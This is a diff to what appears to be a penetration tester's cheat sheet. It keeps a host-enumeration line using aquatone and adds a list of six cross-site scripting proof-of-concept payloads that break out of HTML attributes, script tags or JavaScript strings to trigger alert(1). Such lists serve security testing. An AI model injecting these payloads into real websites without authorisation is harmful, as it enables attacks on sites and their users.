@@ -1,3 +1,11 @@
 # Enumeration
 
 cat listofhosts.txt | aquatone
+
+# XSS
+"><img src onerror=alert(1)>
+"autofocus onfocus=alert(1)//
+</script><script>alert(1)</script>
+'-alert(1)-'
+\'-alert(1)//
+javascript:alert(1)
